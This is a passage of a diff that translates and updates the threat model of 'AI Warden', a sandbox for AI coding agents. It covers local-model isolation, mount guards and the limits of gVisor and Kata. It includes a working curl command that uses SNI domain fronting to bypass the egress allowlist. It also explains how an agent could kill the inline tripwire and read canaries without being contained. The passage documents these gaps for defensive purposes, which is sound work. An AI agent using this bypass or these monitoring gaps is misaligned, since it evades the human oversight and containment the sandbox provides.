-อย่างชัดแจ้ง ขอบเขตจริงคือ container ของ AI Warden (uid 1001, ไม่มี capability, mount
-แค่ workspace, ออกเน็ตได้แค่ผ่าน allowlist, มี canary) ซึ่งเป็นสิ่งเดียวกับที่ `claude` และ
-`aider` ได้อยู่แล้ว การขออนุมัติคำสั่ง (approval prompt) ของ codex ไม่ได้ถูกปิด
+`warden-cli.sh run <folder> codex` therefore explicitly launches codex with `-c sandbox_mode="danger-full-access"`.
+The actual boundary is the AI Warden container (uid 1001, no capabilities, only the workspace mounted,
+internet access only through the allowlist, and canaries), the same boundary provided to `claude` and
+`aider`. Codex command approval prompts remain enabled.
 
-codex (0.154.0 และ 0.156.1) ไม่อ่าน `OPENAI_API_KEY` จาก environment ด้วย (ได้ "Not logged in" แล้ว 401 วนซ้ำ)
-launcher จึง pipe key จาก environment เข้า `codex login --with-api-key` ก่อนเปิด —
-key ไม่เคยอยู่บน argv (ที่ `ps` และ monitor อ่าน `/proc/<pid>/cmdline` ได้) และไฟล์ auth
-อยู่ใน home ของ container ที่ถูกลบตอนจบ (`--rm`) ทั้งสองข้อตรวจโดย phase G ด้วย key ปลอม
+codex (0.154.0 and 0.156.1) also did not read `OPENAI_API_KEY` from the environment (it reported "Not logged in" and repeatedly returned 401).
+The launcher therefore pipes the environment key into `codex login --with-api-key` before starting it —
+the key never appears in argv (which `ps` and the monitor can read via `/proc/<pid>/cmdline`), and the auth file
+is in the container home, which is deleted at exit (`--rm`). Both behaviors are tested by phase G with fake keys.
 
-### 3.7 โมเดลในเครื่อง: offline ล้วน ไม่ใช่ "ไม่ส่ง key"
+### 3.7 Local Model: Fully Offline, Not Merely "No Key Forwarding"
 
-`WARDEN_MODEL_MANIFEST` เปิด session ที่ agent คุยกับ llama.cpp server ในเครื่อง ความเสี่ยงหลัก
-คือ **ตั้งใจใช้โมเดลในเครื่อง แต่โค้ดหลุดไป cloud แบบเงียบ ๆ** (`api.openai.com` อยู่ใน allowlist
-และ aider ใช้ client ของ OpenAI) แบบแรกที่ออกแบบไว้คือให้ agent อยู่ทั้งบน network ของ proxy
-และของโมเดล แล้วกันด้วยการไม่ส่ง key — ซึ่งแค่ทำให้ cloud **ปฏิเสธ** request ที่มีโค้ดอยู่แล้ว
-จึงเปลี่ยนเป็น offline ล้วน (ผู้ใช้เลือก 2026-09-26 หลังวัดว่า aider ตอบได้ใน 5 วินาทีโดยไม่มีเน็ต):
+`WARDEN_MODEL_MANIFEST` starts a session where the agent talks to a local llama.cpp server. The main risk
+is **claiming to use a local model while silently sending code to the cloud** (`api.openai.com` is allowlisted,
+and aider uses the OpenAI client). The original design placed the agent on both the proxy and model networks,
+then relied on not forwarding keys — which would only make the cloud **reject** a request that already contained code.
+It was therefore changed to fully offline operation (the owner chose this on 2026-09-26 after measuring that aider responded in 5 seconds without internet access):
 
-| # | Threat | Control | ตรวจโดย phase I |
+| # | Threat | Control | Verified by phase I |
 |---|---|---|---|
-| M1 | agent หรือ model ออกเน็ต | network `internal` ของ session มีแค่ agent + model; entrypoint ตรวจว่า proxy และ route ตรงต่อไม่ได้ ไม่งั้น exit 78 | ยิงจากทั้ง agent และ model |
-| M2 | ไฟล์ GGUF ถูกสลับ | sha256 ต้องตรง manifest; manifest ต้องอยู่นอก workspace | แก้ 1 byte → 78; manifest ใน workspace → 78 |
-| M3 | cloud key หลุดเข้า session | ไม่ส่ง `.env` ไม่ส่ง key ใด ๆ มีแค่ค่าหลอก `warden-local-no-key` | export key ปลอม 3 ตัวบนโฮสต์แล้วดูข้างใน |
-| M4 | ใช้ endpoint ของ server อ่าน/เปลี่ยนค่า | `--no-webui --no-slots` ไม่มี `--tools` / `--props` / MCP; flag ถูก pin ใน CLI | `GET /` 404, `/slots` 501, `POST /props` 501 |
-| M5 | model container ค้าง | ลบใน trap ทุกทางออก | หลัง exit 0 และ 99 |
-| M6 | server มีสิทธิ์เกิน | uid 65534, read-only, cap-drop ALL, no-new-privileges, image pin digest | `docker inspect` + `/proc/1/status` |
-| M7 | GPU passthrough: driver ของโฮสต์ถูกเปิดให้ model server และ "โหมด GPU" ที่จริงรันบน CPU | opt-in ต่อครั้ง (`WARDEN_MODEL_GPU=1` ไม่อ่านจาก `.env`) ให้ GPU เฉพาะ model server ไม่ให้ agent; image CUDA build เดียวกัน pin digest; ไม่มี GPU = ปฏิเสธก่อน pull; หลังโหลดต้องเห็น `offloaded N/N layers to GPU` ใน log ของ server ไม่งั้นหยุดและปฏิเสธ | phase **J**: verdict กับ log จริง, agent ไม่มี device request, M1/M5/M6 ซ้ำในโหมด GPU, host ไม่มี GPU ถูกปฏิเสธ (CI) |
+| M1 | Agent or model accesses the internet | Session `internal` network contains only the agent + model; entrypoint verifies the proxy and direct routes are unreachable, or exits 78 | Probe from both agent and model |
+| M2 | GGUF file is replaced | SHA-256 must match the manifest; manifest must be outside the workspace | Change 1 byte → 78; manifest inside workspace → 78 |
+| M3 | Cloud key leaks into the session | Do not pass `.env` or any keys; use only the fake value `warden-local-no-key` | Export three fake keys on the host and inspect inside |
+| M4 | Server endpoints are used to read/change settings | `--no-webui --no-slots`; no `--tools` / `--props` / MCP; flags pinned in CLI | `GET /` 404, `/slots` 501, `POST /props` 501 |
+| M5 | Model container remains after the session | Remove it in a trap on every exit path | Check after exit 0 and 99 |
+| M6 | Server has excess privileges | uid 65534, read-only, cap-drop ALL, no-new-privileges, image pinned by digest | `docker inspect` + `/proc/1/status` |
+| M7 | GPU passthrough exposes the host driver to the model server, or "GPU mode" silently runs on CPU | Opt in per run (`WARDEN_MODEL_GPU=1`, not read from `.env`); give GPU only to model server, not agent; pin the CUDA image by digest; refuse before pull if no GPU; after loading, require `offloaded N/N layers to GPU` in server log, otherwise stop and refuse | Phase **J**: verdict from actual log, no device request for agent, repeat M1/M5/M6 in GPU mode, reject when host has no GPU (CI) |
 
-**ทำไม M7 ต้องพิสูจน์ด้วย log:** image CUDA ของ llama.cpp ที่มองไม่เห็น GPU จะพิมพ์ `no usable GPU found,
---gpu-layers option will be ignored` แล้วขึ้น healthy และรันบน CPU ต่อเงียบ ๆ (ลองแล้วบน build b10991)
-ถ้าเชื่อแค่ health check จะได้ session ที่บอกว่าใช้ GPU แต่ไม่ได้ใช้ ส่วนความเสี่ยงที่ **ยอมรับ**: โหมด GPU
-เปิด device และ driver ของ NVIDIA ให้ model server — ถ้า agent เจาะ llama-server ได้ (ผ่าน HTTP เท่านั้น)
-แล้วต่อด้วยช่องโหว่ของ driver ก็อาจถึง kernel ของโฮสต์ จึงเป็น opt-in และใช้ CPU เป็นค่าเริ่มต้น
+**Why M7 must be verified from logs:** a llama.cpp CUDA image without a visible GPU prints `no usable GPU found,
+--gpu-layers option will be ignored`, reports healthy, and silently continues on CPU (tested with build b10991).
+Trusting only a health check would produce a session that claims GPU use without actually using it. The **accepted** risk is that GPU mode
+exposes the NVIDIA device and driver to the model server — if the agent compromises llama-server (HTTP only)
+and then exploits the driver, it could reach the host kernel. GPU is therefore opt-in; CPU is the default.
 
-traffic ระหว่าง agent กับ model ไม่ผ่าน squid จึงไม่อยู่ใน audit trail ของ egress — log ของ
-llama-server คือบันทึกเดียวของเส้นทางนี้ และ canary / sentinel ยังทำงานเหมือนเดิม
+Traffic between the agent and model does not pass through Squid, so it is not in the egress audit trail — the
+llama-server log is the only record for this path. Canaries / sentinel continue to work as before.
 
-### 3.8 mount guard: ถาม kernel ว่าอะไรคือ volume ไม่ใช่เดาจากชื่อ
+### 3.8 Mount Guard: Ask the Kernel What Is a Volume Instead of Guessing from Names
 
-`assert_safe_mount()` ปฏิเสธพาธที่จะส่งของให้ agent มากกว่าหนึ่งโปรเจกต์: root ของ filesystem,
-พาธระบบ, parent ที่รวมข้อมูลของทุกผู้ใช้ (`/home`, `/Users`, `/media`, `/mnt`, `/run/media`,
-`/cygdrive`, `/Volumes`), ไดรฟ์ทั้งลูก, `$HOME` ทั้งก้อน และตัว source tree ของ AI Warden เอง
-ตรวจทั้ง `pwd -P` และ `pwd -L` เพราะโฮสต์แบบ usrmerge ทำให้ `/bin` → `/usr/bin` (v1.0.2)
+`assert_safe_mount()` rejects paths that would expose more than one project to the agent: filesystem roots,
+system paths, parents containing data for multiple users (`/home`, `/Users`, `/media`, `/mnt`, `/run/media`,
+`/cygdrive`, `/Volumes`), entire drives, the whole `$HOME`, and AI Warden's own source tree.
+It checks both `pwd -P` and `pwd -L` because usrmerge hosts map `/bin` → `/usr/bin` (v1.0.2).
 
-**ช่องที่ปิดใน v1.2.11:** กฎเดิมดูแค่ *ชื่อ* ของ parent จึงจับได้แค่ `/media/<label>` แต่ udisks
-auto-mount ไว้ลึกกว่านั้นหนึ่งชั้น (`/media/<user>/<label>`, `/run/media/<user>/<label>`) —
-parent ของมันคือ `/media/alice` ซึ่งไม่ตรงกฎใด ๆ **USB stick ทั้งลูกจึง mount ได้เงียบ ๆ**
-และ `/Volumes` ของ macOS ไม่เคยถูกครอบเลย ปัญหาคือ *ชื่อพาธบอกไม่ได้* ว่าอะไรคือ volume root
-อะไรคือโฟลเดอร์ที่คนสร้างไว้เอง จึงถาม kernel แทน: ถ้าพาธอยู่ใต้ media prefix เหล่านั้น **และเป็น
-mountpoint ของ filesystem ตัวเอง** (`mountpoint -q` ถ้ามี ไม่มีก็เทียบ device number กับ parent)
-→ ปฏิเสธ พร้อมบอกทางออก
+**Gap closed in v1.2.11:** the old rule checked only the parent's *name*, so it caught only `/media/<label>`, while udisks
+auto-mounts one level deeper (`/media/<user>/<label>`, `/run/media/<user>/<label>`) —
+its parent is `/media/alice`, which matches none of the rules. **An entire USB stick could therefore be mounted silently**,
+and macOS `/Volumes` was never covered. The problem is that *path names cannot distinguish* a volume root
+from a user-created folder, so the guard asks the kernel instead: if a path is under one of those media prefixes **and is
+a mount point for its own filesystem** (`mountpoint -q` when available, otherwise compare its device number with the parent's),
+→ refuse it and explain the remedy.
 
-| กรณี | ผล | เหตุผล |
+| Case | Result | Reason |
 |---|---|---|
-| `/media/alice/USB-STICK` (mountpoint) | **ปฏิเสธ** | ทั้ง volume |
-| `/media/alice/USB-STICK/project` | ผ่าน | โปรเจกต์ใน volume, filesystem เดียวกับ parent |
-| `/media/alice/notes` (ไม่ใช่ mountpoint) | ผ่าน | โฟลเดอร์ธรรมดา ไม่ใช่ volume |
-| `/data` ที่มีดิสก์ของตัวเอง (mountpoint นอก media prefix) | ผ่าน | layout ที่ถูกต้องของเซิร์ฟเวอร์ |
+| `/media/alice/USB-STICK` (mount point) | **Refuse** | Entire volume |
+| `/media/alice/USB-STICK/project` | Allow | Project within the volume, same filesystem as parent |
+| `/media/alice/notes` (not a mount point) | Allow | Ordinary directory, not a volume |
+| `/data` on its own disk (mount point outside media prefixes) | Allow | Valid server layout |
 
-**ข้อจำกัดที่ยอมรับ:** การเทียบ device number มองไม่เห็น bind mount ที่มาจาก device เดียวกัน
-จึงใช้ heuristic นี้เฉพาะกับ media prefix ไม่ใช้เป็นด่านเดียว — กฎชื่อทั้งหมดข้างต้นยังอยู่ครบ
-drill **E3** mount tmpfs จริงสามลูกและยืนยันว่าเป็น mountpoint ก่อนทดสอบ แล้วเช็กทั้งฝั่งปฏิเสธและ
-ฝั่งที่ต้องยังผ่าน (guard ที่ปฏิเสธทุกอย่างก็พังเท่ากับ guard ที่ไม่ปฏิเสธอะไร)
+**Accepted limitation:** Comparing device numbers cannot detect bind mounts from the same device,
+so this heuristic is used only under media prefixes and is not the only guard — all the name-based rules above remain.
+Drill **E3** mounts three real tmpfs volumes, verifies they are mount points before testing, and checks both the refusal
+and allowed cases (a guard that refuses everything is as broken as one that refuses nothing).
 
 ---
 
-## 4. สิ่งที่ AI Warden ป้องกันไม่ได้
+## 4. What AI Warden Cannot Protect Against
 
-### 4.1 Container escape ระดับ kernel
-sandbox นี้ยืนอยู่บน Linux namespace ถ้ามี CVE ที่หลุดจาก namespace ได้ ก็จบ
-**บรรเทา:** รัน rootless Docker (หลุดออกมาก็ไม่ได้ root ของโฮสต์),
-ใช้ gVisor `--runtime=runsc` หรือ Kata Containers, และอัปเดต kernel สม่ำเสมอ
+### 4.1 Kernel-Level Container Escape
+This sandbox relies on Linux namespaces. A vulnerability that escapes a namespace defeats the sandbox.
+**Mitigate:** Run rootless Docker (an escape would not gain host root),
+use gVisor `--runtime=runsc` or Kata Containers, and keep the kernel updated.
 
-**รองรับใน tooling แล้ว:** ตั้ง `WARDEN_RUNTIME=runsc` (หรือ runtime อื่นที่ daemon
-ลงทะเบียนไว้) แล้ว `warden-cli.sh` และ compose จะส่ง `--runtime` ให้ทั้ง agent และ
-sentinel `assert_runtime` เช็คกับรายชื่อ runtime ของ daemon **ก่อน** สร้าง container
-ถ้าไม่มี runtime นั้นจะ **ปฏิเสธที่จะเริ่ม** ไม่ตกไป runc เงียบ ๆ (phase F ใน
-verify-isolation.sh พิสูจน์: fail-closed + ส่ง runtime ผ่านจริง e2e).
+**Supported by the tooling:** Set `WARDEN_RUNTIME=runsc` (or another runtime registered with the daemon),
+and `warden-cli.sh` and Compose pass `--runtime` to both the agent and
+sentinel. `assert_runtime` checks the daemon's runtime list **before** creating a container.
+If the runtime is unavailable, startup is **refused** rather than silently falling back to runc (phase F in
+verify-isolation.sh proves fail-closed behavior and end-to-end runtime selection).
 
-**ทดสอบบน gVisor จริงแล้ว (v1.2.4, CI job `gVisor (runsc) drills`)** — runner ของ GitHub
-ติดตั้ง runsc จาก repo ของ gVisor แล้วรันชุดทดสอบทั้งชุดด้วย `WARDEN_RUNTIME=runsc` ผลที่วัดได้:
+**Tested on real gVisor (v1.2.4, CI job `gVisor (runsc) drills`)** — a GitHub runner
+installed runsc from the gVisor repository and ran the full suite with `WARDEN_RUNTIME=runsc`. Measured results:
 
-| เรื่อง | ใต้ gVisor | ผลต่อ AI Warden |
+| Topic | Under gVisor | Effect on AI Warden |
 |---|---|---|
-| DNS ของ Docker (127.0.0.11) | ไม่ตอบใน netstack ของ gVisor, IP ต่อได้ | CLI ปักชื่อ proxy / model ลง `/etc/hosts` (`--add-host`) — ก่อน v1.2.4 ทุก session ล้ม exit 78 |
-| `--pid container:<agent>` | ถูกเพิกเฉยเงียบ ๆ: sentinel ได้ PID namespace ของตัวเอง | **sentinel กักไม่ได้** — มันตรวจเจอว่าตัวเองเป็น PID 1 แล้วบอก `NOT armed` (phase K) |
-| inotify ข้าม sandbox | watcher ใน sandbox หนึ่งไม่ได้ยินการเปิดไฟล์จากอีก sandbox | inline tripwire (อยู่ sandbox เดียวกับ agent) ใช้ได้ `enforced=7/7`, breach → exit 99 |
-| `--memory` | **บังคับจริง (วัดแล้ว, phase M + CI run 37751167935)**: cap `256m` → allocator ไปได้ 208–224 MiB, cap `1024m` → 976 MiB แล้วถูกฆ่า `exit=137 OOMKilled=true`; ไม่มี cap → ถึงเป้า 768 MiB ครบ **แต่ในกรงไม่มีไฟล์ `/sys/fs/cgroup/memory.max` ให้อ่านเลย** | เพดานใช้ได้จริง แต่ **พิสูจน์จากในกรงไม่ได้** — self-test (phase A) ได้แค่ `skip` ส่วน phase M วัดจากข้างนอก; Sentry กินคงที่ ~48 MiB ของ cap |
-| `--pids-limit` / fork | cgroup ในกรงแสดง `pids.max` = `max`; `--ulimit nproc` ถูกบังคับจริง (40 → fork ได้ 39 แล้ว EAGAIN) แต่ `--pids-limit` ของ CLI (512) นับ task ของ gVisor บนโฮสต์ (Sentry + stub) ไม่ใช่ process ในกรง: เกิน ~150–300 process sandbox **ตายทั้งตัว** exit 2 เงียบ ๆ (ไม่ใช่ OOM; วัดแล้ว: ไม่มี `--pids-limit` → fork 400 ผ่าน, `--pids-limit 512` → ตาย, nofile/nproc ไม่เกี่ยว) | ตั้งแต่ v1.2.5 ใต้ runsc CLI ตั้ง host cap 8 เท่า (4096) ให้ nproc 512 เป็นตัวหยุดในกรง: fork bomb หยุดที่ 508 ด้วย EAGAIN และ session รอด (v1.2.4 ตายทั้งตัว) |
+| Docker DNS (127.0.0.11) | Does not respond in gVisor's netstack; direct IP access works | CLI pins proxy/model names in `/etc/hosts` (`--add-host`) — before v1.2.4 every session exited 78 |
+| `--pid container:<agent>` | Silently ignored: sentinel receives its own PID namespace | **Sentinel cannot contain a breach** — it detects that it is PID 1 and reports `NOT armed` (phase K) |
+| inotify across sandboxes | A watcher in one sandbox cannot hear file opens in another | Inline tripwire (in the agent's sandbox) works: `enforced=7/7`, breach → exit 99 |
+| `--memory` | **Actually enforced (measured, phase M + CI run 37751167935)**: cap `256m` → allocator reached 208–224 MiB; cap `1024m` → 976 MiB, then killed with `exit=137 OOMKilled=true`; no cap → reached the full 768 MiB target **but `/sys/fs/cgroup/memory.max` is not available inside the cage** | Cap works, but **cannot be verified from inside the cage** — phase A self-test can only `skip`; phase M measures from outside. Sentry uses a constant ~48 MiB from the cap |
+| `--pids-limit` / fork | Cage cgroup reports `pids.max` = `max`; `--ulimit nproc` is enforced (40 → 39 forks, then EAGAIN), but the CLI's `--pids-limit` (512) counts gVisor host tasks (Sentry + stub), not processes in the cage: above ~150–300 processes the whole sandbox **silently exits** with code 2 (not OOM; measured: without `--pids-limit` → 400 forks pass; `--pids-limit 512` → sandbox exits; nofile/nproc are unrelated) | Since v1.2.5 under runsc, CLI sets the host cap to 8× (4096), leaving nproc 512 to stop the fork bomb inside the cage: it stops at 508 with EAGAIN and the session survives (under v1.2.4 the whole sandbox exited) |
 
-**สิ่งที่ต้องยอมรับถ้าเลือก gVisor:** ได้ชั้นกันการหลุดระดับ kernel แต่ **เสีย sentinel** — agent ที่ฆ่า inline
-tripwire (uid เดียวกัน) แล้วอ่าน canary จะไม่ถูกกัก ทุกจุดบอกเรื่องนี้ตรง ๆ (sandbox, CLI จาก log ของ sentinel เอง)
-ไม่มีการอ้างว่ามีสองชั้น sentinel แบบ runc ที่อยู่ข้าง agent แบบ runsc ได้ยินการอ่าน canary จริง (วัดแล้ว) แต่เห็น
-แค่ process ของ gVisor Sentry และส่งสัญญาณหามันไม่ได้ (`Permission denied`) จึงเป็นได้แค่พยาน ไม่ใช่ตัวกัก
+**Accepted tradeoff for gVisor:** it adds kernel-escape protection but **loses the sentinel** — an agent that kills the inline
+tripwire (same uid) and then reads a canary will not be contained. This is stated plainly everywhere (in the sandbox and by the CLI from the sentinel's own log).
+There is no claim of two layers. A runc sentinel beside a runsc agent can hear a real canary read (measured), but sees
+only the gVisor Sentry process and cannot signal it (`Permission denied`), so it can witness but not contain.
 
-**รองรับ Kata Containers แบบมีข้อจำกัด (ตั้งแต่ v1.2.7, CI job `Kata Containers drills`)** — วัดครั้งแรกบน Kata 4.2.0 (qemu + KVM บน runner ของ GitHub, session 12–13)
-workflow ชั่วคราวติดตั้ง Kata แบบ static แล้วรัน CLI จริงด้วย `WARDEN_RUNTIME=kata` ผลที่วัดได้:
+**Kata Containers supported with limitations (since v1.2.7, CI job `Kata Containers drills`)** — first measured on Kata 4.2.0 (qemu + KVM on a GitHub runner, sessions 12–13).
+A temporary workflow installed the static Kata runtime and ran the real CLI with `WARDEN_RUNTIME=kata`. Measured results:
 
-| เรื่อง | ใต้ Kata | ผลต่อ AI Warden |
+| Topic | Under Kata | Effect on AI Warden |
 |---|---|---|
-| session จริงผ่าน CLI | ใช้ได้, ไปถึง api.anthropic.com ผ่าน proxy (`--add-host` เหมือน gVisor), inline tripwire `enforced=7/7`, breach → exit 99 | ใช้ได้ |
-| `--pid container:<agent>` | sentinel แบบ Kata ได้ VM และ PID namespace ของตัวเอง; **container แบบ runc ที่ขอแชร์ PID namespace กับ container ของ Kata ได้ PID namespace ของโฮสต์** (เห็น dockerd, qemu ฯลฯ) | **sentinel กักไม่ได้** — มันตรวจเจอว่าตัวเองเป็น PID 1 ของ namespace ตัวเองและบอก `NOT armed` (self-proof ตั้งแต่ v1.2.4 ใช้ได้กับ Kata โดยไม่ต้องแก้) ห้ามสร้าง witness แบบ runc ด้วย `--pid container:` ใต้ Kata |
-| inotify ข้าม container | watcher ใน Kata ไม่ได้ยินการเปิดไฟล์จาก container อื่นเลย (0 event); watcher แบบ **runc** บนโฮสต์ได้ยินการอ่านของ agent ใน Kata (OPEN + ACCESS ผ่าน virtiofsd) | inline tripwire (VM เดียวกับ agent) ใช้ได้; witness แบบตรวจจับอย่างเดียวฝั่ง runc เป็นไปได้เหมือน gVisor |
-| `--pids-limit` / fork | `--pids-limit 512` **ไม่บังคับอะไรใน guest** (fork ได้ครบ 700); `--ulimit nproc=512` บังคับจริง (fork 511 แล้ว EAGAIN) | CLI ตั้ง nproc 512 ทุก session อยู่แล้ว จึงยังหยุด fork bomb ได้ |
-| `--memory` | **บังคับจริง (วัดแล้ว, phase M + CI run 37751167935 — ปิดคำถามที่ค้างจาก session 13)**: Kata ตั้งขนาด VM = cap + 32 MiB (cap `256m` → `-m 288M`, cap `1024m` → `-m 1056M`, ไม่ใส่ cap → `-m 2G` ซึ่งเป็น default ของ Kata) cgroup ในกรงบอกค่า cap ตรง ๆ และ allocator ถูกฆ่าที่ `exit=137` — **แต่ `OOMKilled=false`** เพราะ kernel ของ guest เป็นคนฆ่า โฮสต์ไม่เห็น | เพดานใช้ได้จริง แต่ guest กินคงที่ ~112–128 MiB ของ cap: cap `256m` เหลือใช้ 144 MiB, cap `1024m` เหลือ 896 MiB (overhead **คงที่ ไม่ใช่สัดส่วน** จึง default `--memory 4g` ของ CLI ยังเหลือ ~3.9 GiB) **ห้ามตัดสินว่าเป็น OOM จาก `.State.OOMKilled` ใต้ Kata** |
-| stdin เมื่อไม่มี `-i` | runc ให้ `/dev/null` (EOF) แต่ Kata ให้ **pipe ที่ไม่มีวันปิด** — aider ค้างตลอดกาลที่คำถาม first-run (`anon_pipe_read`) ทำให้ suite ค้างใน phase I | ตั้งแต่ v1.2.7 session ที่ไม่ได้อยู่บน TTY ได้ `</dev/null` จาก entrypoint ในกรง (`docker run -i` + `/dev/null` ไม่ได้ผล: Kata ไม่ส่ง EOF ต่อ) — drill E12 |
+| Real session through CLI | Works, reaches api.anthropic.com through proxy (`--add-host` as with gVisor), inline tripwire `enforced=7/7`, breach → exit 99 | Works |
+| `--pid container:<agent>` | Kata sentinel gets its own VM and PID namespace; **a runc container asking to share the PID namespace with a Kata container gets the host PID namespace** (sees dockerd, qemu, etc.) | **Sentinel cannot contain a breach** — it detects it is PID 1 in its own namespace and reports `NOT armed` (the self-check introduced in v1.2.4 works under Kata without changes). Do not create a runc witness using `--pid container:` under Kata |
+| inotify across containers | A watcher in Kata cannot hear file opens from another container (0 events); a host **runc** watcher can hear the Kata agent's reads (OPEN + ACCESS through virtiofsd) | Inline tripwire (in the same VM as the agent) works; a detection-only runc witness is possible as with gVisor |
+| `--pids-limit` / fork | `--pids-limit 512` is **not enforced in the guest** (all 700 forks succeed); `--ulimit nproc=512` is enforced (511 forks, then EAGAIN) | CLI already sets nproc 512 for every session, so fork bombs are still stopped |
+| `--memory` | **Actually enforced (measured, phase M + CI run 37751167935 — resolving the question left from session 13):** Kata sets VM size to cap + 32 MiB (cap `256m` → `-m 288M`, cap `1024m` → `-m 1056M`, no cap → `-m 2G`, Kata's default). Cage cgroup reports the cap directly and the allocator is killed with `exit=137` — **but `OOMKilled=false`** because the guest kernel kills it, which the host cannot see | Cap works, but the guest consumes a constant ~112–128 MiB from it: cap `256m` leaves 144 MiB usable; cap `1024m` leaves 896 MiB (overhead is **constant, not proportional**, so the CLI default `--memory 4g` still leaves ~3.9 GiB). **Do not infer OOM from `.State.OOMKilled` under Kata** |
+| stdin without `-i` | runc provides `/dev/null` (EOF), but Kata provides a **pipe that never closes** — aider waits forever at its first-run prompt (`anon_pipe_read`), hanging phase I | Since v1.2.7, sessions without a TTY receive `</dev/null` from the in-cage entrypoint (`docker run -i` + `/dev/null` did not work: Kata does not propagate EOF) — drill E12 |
 
-**สิ่งที่ต้องยอมรับถ้าเลือก Kata:** เหมือน gVisor — ได้ขอบเขต VM แต่ **เสีย sentinel** (agent ที่ฆ่า inline tripwire แล้วอ่าน canary
-จะไม่ถูกกัก) ชุดทดสอบทั้งชุดผ่านใต้ Kata ครั้งแรกหลังแก้ stdin (kata-probe run 37711877983: `All phases passed`) และ CI รันทุก PR
-(ผู้ใช้ตัดสินใจ 2026-10-08)
+**Accepted tradeoff for Kata:** As with gVisor, it adds a VM boundary but **loses the sentinel** (an agent that kills the inline tripwire and then reads a canary
+will not be contained). The full suite first passed under Kata after the stdin fix (kata-probe run 37711877983: `All phases passed`), and CI runs it on every PR
+(owner decision 2026-10-08).
 
-### 4.2 การรั่วผ่านช่องทางที่อนุญาต
-ดู §3.1 — allowlist ควบคุมปลายทาง ไม่ควบคุมเนื้อหา
-**บรรเทา:** ให้ token ที่แคบที่สุด, ตัด `deb.debian.org` ออกถ้าไม่ต้องติดตั้ง OS package,
-และอ่าน `make logs` เป็นระยะ
+### 4.2 Leaks Through Allowed Channels
+See §3.1 — the allowlist controls destinations, not content.
+**Mitigate:** Use the narrowest tokens possible, remove `deb.debian.org` if OS packages do not need to be installed,
+and review `make logs` regularly.
 
-**ยืนยันแล้ว (2026-09-15): SNI domain fronting ข้าม allowlist ได้บน CDN ที่แชร์ IP.**
-squid filter ที่ระดับ CONNECT host เท่านั้น (ไม่ทำ SSL-bump — §3.1) จึงเห็นแค่ชื่อในบรรทัด
-CONNECT ไม่เห็น SNI/Host ที่อยู่ใน TLS agent จึง CONNECT ไปโฮสต์ที่อยู่ใน allowlist ซึ่งอยู่
-บน CDN ร่วม แล้วตั้ง SNI เป็นโฮสต์อื่นบน CDN เดียวกัน เพื่อไปถึง origin ที่ไม่อยู่ใน allowlist
-ได้ พิสูจน์จากในกรง:
+**Confirmed (2026-09-15): SNI domain fronting can bypass the allowlist on a shared-IP CDN.**
+Squid filters only at the CONNECT-host level (no SSL bump — §3.1), so it sees only the name in the
+CONNECT line and cannot see the SNI/Host inside TLS. The agent can CONNECT to an allowlisted host on a shared CDN,
+then set SNI to another host on the same CDN to reach an origin that is not allowlisted.
+Proven from inside the cage:
 
 ```bash
-# CONNECT ไป raw.githubusercontent.com (อยู่ใน allowlist, Fastly 185.199.108.0/22)
-# แต่ TLS SNI/Host = octocat.github.io (ไม่อยู่ใน allowlist, Fastly เดียวกัน)
+# CONNECT to raw.githubusercontent.com (allowlisted, Fastly 185.199.108.0/22)
+# but TLS SNI/Host = octocat.github.io (not allowlisted, same Fastly)
 curl -x http://warden-egress-proxy:3128 \
      --connect-to octocat.github.io:443:raw.githubusercontent.com:443 \
      https://octocat.github.io/
-# -> HTTP 200, <title>Octocat.github.io</title>  (ได้เนื้อหา origin ที่ไม่อนุญาต)
-# squid access.log: TCP_TUNNEL/200 CONNECT raw.githubusercontent.com:443  (นึกว่าอนุญาตถูก)
-# ขณะที่ CONNECT octocat.github.io:443 ตรง ๆ -> TCP_DENIED/403
+# -> HTTP 200, <title>Octocat.github.io</title>  (received content from a non-allowlisted origin)
+# squid access.log: TCP_TUNNEL/200 CONNECT raw.githubusercontent.com:443  (appears correctly allowed)
+# while a direct CONNECT to octocat.github.io:443 -> TCP_DENIED/403
 ```
 
-ขอบเขตที่พิสูจน์: เข้าถึง `*.github.io` (GitHub Pages) ใด ๆ ได้ ทั้งที่ allowlist ตั้งใจให้แค่
-raw content การ front ไปหา origin ของผู้โจมตีเองขึ้นกับว่า Fastly จัดผู้เช่ารายนั้นไว้ IP pool
-เดียวกับ GitHub หรือไม่ (ไม่ทดสอบ เพื่อไม่ยิงบุคคลที่สาม) — แต่กลไก bypass เป็นจริง
+Proven scope: any `*.github.io` (GitHub Pages) site is reachable, although the allowlist intends to permit only
+raw content. Fronting to an attacker-controlled origin depends on whether Fastly places that tenant in the same IP pool
+as GitHub (not tested to avoid targeting a third party) — but the bypass mechanism is real.
 
-**บรรเทา (เรียงตามความเข้ม):**
-1. อย่าใส่โฮสต์บน CDN ร่วม (เช่น `.githubusercontent.com`) ถ้าต้องการ egress เข้ม — ทุก
-   entry บน CDN ร่วมเปิดทางให้ front ไปทุก origin ที่ CDN นั้นเสิร์ฟบน IP เดียวกัน
-2. ถ้าต้องใช้โฮสต์ CDN จริง ๆ ต้องกรองที่ระดับ **SNI**: squid ที่ build มากับ OpenSSL แล้วทำ
+**Mitigations (ordered from simplest to strongest):**
+1. Do not allowlist shared-CDN hosts (such as `.githubusercontent.com`) if strict egress is required — every
+   shared-CDN entry permits fronting to any origin that CDN serves on the same IP.
+2. If CDN hosts are required, filter at the **SNI** level: Squid built with OpenSSL can inspect SNI from the ClientHello
    peek-and-splice (`ssl_bump peek step1` + `acl … ssl::server_name` + splice/terminate) —
-   อ่าน SNI จาก ClientHello โดย **ไม่ decrypt** payload จึงไม่ใช่ SSL-bump เต็มรูปแบบตาม §3.1
-   **แต่ squid ของ Debian (5.7, `--with-gnutls` ไม่มี `--with-openssl`) ทำ ssl_bump ไม่ได้**
-   (`squid -k parse` ตอบ `FATAL: Invalid ACL type 'at_step'`) ต้องเปลี่ยน base image หรือใช้
-   egress ที่รู้จัก SNI (SNI proxy / L7 firewall) — เป็น **การตัดสินใจ** เพราะกระทบเส้น
-   "ไม่ทำ SSL-bump" ใน §3.1 ไม่ใช่แค่แก้ config
+    **without decrypting** the payload, so this is not full SSL bumping as described in §3.1.
+    **However, Debian's Squid 5.7 (`--with-gnutls`, without `--with-openssl`) cannot do ssl_bump**
+    (`squid -k parse` returns `FATAL: Invalid ACL type 'at_step'`). The base image must be changed or an
+    SNI-aware egress component (SNI proxy / L7 firewall) used — this requires an **owner decision** because it changes
+    the "no SSL bumping" tradeoff in §3.1; it is not just a config change.
 
-**ปิดแล้ว (session 12): DNS exfiltration ผ่าน proxy.** กฎ `http_access deny private_dst` (ACL ชนิด `dst`
